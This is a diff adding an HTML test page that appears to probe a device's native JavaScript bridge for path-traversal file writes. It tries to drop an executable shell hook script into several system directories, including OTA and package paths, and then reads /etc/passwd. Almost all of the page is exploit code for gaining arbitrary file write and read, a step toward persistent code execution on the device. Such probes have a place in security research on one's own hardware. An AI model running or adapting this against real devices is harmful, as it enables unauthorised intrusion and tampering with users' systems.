@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Múltiplos Diretórios Test</title>
+<style>
+  html, body { margin: 0; padding: 10px; background: #000; color: #ccc; font-family: monospace; }
+  #out { padding: 10px; white-space: pre-wrap; }
+  .ok { color: #8f8; } .err { color: #f88; } .warn { color: #fd6; } .hdr { color: #6cf; }
+  button { background: #222; color: #8f8; border: 2px solid #8f8; padding: 10px 20px; margin: 5px; cursor: pointer; }
+</style>
+</head>
+<body>
+<h1>Múltiplos Diretórios Test (Traversal Write)</h1>
+<div class="section">
+<button onclick="testAll()">TESTAR TODOS DIRETÓRIOS</button>
+<button onclick="clearOutput()">LIMPAR</button>
+</div>
+<div id="out">Clique para testar escrita em múltiplos diretórios...</div>
+
+<script>
+(function () {
+  var el = document.getElementById("out");
+  function line(t, c) { var d = document.createElement("div"); d.textContent = t; if (c) d.className = c; el.appendChild(d); }
+
+  var testPaths = [
+    "/var/local/otaTest.sh",
+    "../var/local/otaTest.sh",
+    "/data/local/tmp/otaTest.sh",
+    "../data/local/tmp/otaTest.sh",
+    "/tmp/otaTest.sh",
+    "../tmp/otaTest.sh",
+    "/APPS/pkgs/test_hook.sh",
+    "/mnt/sdcard/test_hook.sh"
+  ];
+
+  var hookContent = "#!/bin/sh\n[ -f /var/local/hook.off ] && exit 0\nexec > /var/local/otaTest.log 2>&1\necho $(date): hook via traversal\n";
+
+  function testAll() {
+    line("=== MULTI-DIR WRITE TEST ===", "hdr");
+    line("Timestamp: " + new Date().toISOString(), "warn");
+
+    testPaths.forEach(function(path, idx) {
+      setTimeout(function() {
+        line("\n[" + (idx+1) + "] " + path, "warn");
+        try {
+          var r = HiUtils_createRequest("fileWrite", {
+            path: path,
+            mode: 0o755,
+            writedata: hookContent
+          });
+          line("Result: ret=" + (r?.ret === true ? "true" : r?.ret), "ok");
+          line("Message: " + (r?.msg || "none"), r?.ret === true ? "ok" : "err");
+        } catch(e) {
+          line("Exception: " + e.message, "err");
+        }
+      }, idx * 500);
+    });
+
+    // Verificar leitura de /etc/passwd como teste
+    setTimeout(function() {
+      line("\n[VERIFY] Leitura de /etc/passwd:", "warn");
+      var r = HiUtils_createRequest("fileRead", { path: "/etc/passwd", mode: 0 });
+      line("Ret: " + (r?.ret === true ? "OK" : "FAIL"));
+    }, 4000);
+  }
+
+  function clearOutput() { el.innerHTML = ''; }
+})();
+</script>
+</body>
+</html>
